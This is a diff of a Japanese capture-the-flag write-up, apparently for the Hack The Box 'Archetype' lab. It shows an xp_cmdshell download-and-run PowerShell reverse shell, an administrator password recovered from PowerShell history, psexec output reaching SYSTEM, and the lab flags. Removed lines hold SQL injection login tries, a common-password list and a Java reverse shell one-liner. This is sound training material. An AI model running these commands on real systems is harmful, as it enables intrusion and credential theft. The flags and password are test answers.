@@ -246,66 +246,40 @@ ReverseShellが実行され、Attacker側PCの4242ポートに接続しに行く
 SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.151:8000/rev.ps1") | powershell -noprofile'
 ```
 
-5. 
+5. ncでListenしていたポートでシェルが開く
 
+```C:\Users\sql_svc\Desktop```にいくと、user.txtがあり、フラグがた。
+x3e7b102e78218e935bf3f4951fec21a3
 
+## 管理者権限を取得
 
-
-
-
-
-
-
-
-
-
-
-
-
-ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
+コマンド履歴の中にID/Passwordがある。
 ```text
-username: admin '#
-password: tekitou
+type C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+
+net.exe use T: \\Archetype\backups /user:administrator MEGACORP_4dm1n!!
 ```
 
-ブラウザにログインして、それっぽいID/PWで試し見る
+あとは、psexec.pyでログインできた。
 ```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
+$ psexec.py administrator@10.129.46.122                                       Impacket v0.9.25.dev1+20211027.123255.1dad8f7f - Copyright 2021 SecureAuth Corporation
+
+Password:
+[*] Requesting shares on 10.129.46.122.....
+[*] Found writable share ADMIN$
+[*] Uploading file vANmdUqa.exe
+[*] Opening SVCManager on 10.129.46.122.....
+[*] Creating service ZcRn on 10.129.46.122.....
+[*] Starting service ZcRn.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 10.0.17763.2061]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32> whoami
+nt authority\system
+
+...
+
+c:\Users\Administrator\Desktop> type root.txt
+b91ccec3305e98240082d4474b848528
 ```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-ソフトバージョンをもとに、github等で脆弱性まとめがないか探してみる。
-ついでに、mfsconsole関連で攻撃方法がないか調べてみる。
